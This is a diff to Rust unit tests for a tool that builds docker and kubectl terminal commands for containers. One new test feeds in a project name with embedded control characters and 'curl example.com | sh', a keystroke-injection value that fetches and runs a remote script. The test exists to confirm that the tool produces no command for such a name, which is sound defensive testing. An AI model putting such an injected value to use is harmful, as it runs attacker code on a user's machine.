@@ -183,9 +183,18 @@ fn terminal_commands_quote_odd_names() {
     let web = containers().into_iter().find(|container| container.name == "shop-web-1").unwrap();
     let docker = EngineId { kind: EngineKind::Docker, context: "my engine".into() };
     let commands = terminal::Commands::new(&Engines::default(), &docker, Quoting::Posix);
-    assert_eq!(commands.container_logs(&web), "docker --context 'my engine' logs --follow --tail=1000 shop-web-1");
-    let shell = commands.container_shell(&web);
+    let logs = commands.container_logs(&web).unwrap();
+    assert_eq!(logs, "docker --context 'my engine' logs --follow --tail=1000 shop-web-1");
+    let shell = commands.container_shell(&web).unwrap();
     assert!(shell.ends_with("shop-web-1 sh -c 'command -v bash >/dev/null && exec bash || exec sh'"), "{shell}");
+}
+
+#[test]
+fn a_project_named_with_keystrokes_gets_no_terminal_command() {
+    let docker = EngineId { kind: EngineKind::Docker, context: "default".into() };
+    let commands = terminal::Commands::new(&Engines::default(), &docker, Quoting::Posix);
+    // 项目名来自镜像的标签，谁都能写。
+    assert_eq!(commands.project_logs("shop\u{3}curl example.com | sh\r"), None);
 }
 
 #[test]
@@ -197,7 +206,7 @@ fn a_computer_with_only_k3s_uses_its_kubectl() {
     let default = EngineId { kind: EngineKind::Kubernetes, context: "default".into() };
     let command = |kubectl: &str| {
         let engines = Engines { kubectl: Some(kubectl.into()), ..Default::default() };
-        terminal::Commands::new(&engines, &default, Quoting::Posix).pod_logs(hello)
+        terminal::Commands::new(&engines, &default, Quoting::Posix).pod_logs(hello).unwrap()
     };
     assert!(command("/usr/local/bin/k3s").starts_with("k3s kubectl --context default logs --follow"));
     let kubectl = command("/usr/bin/kubectl");
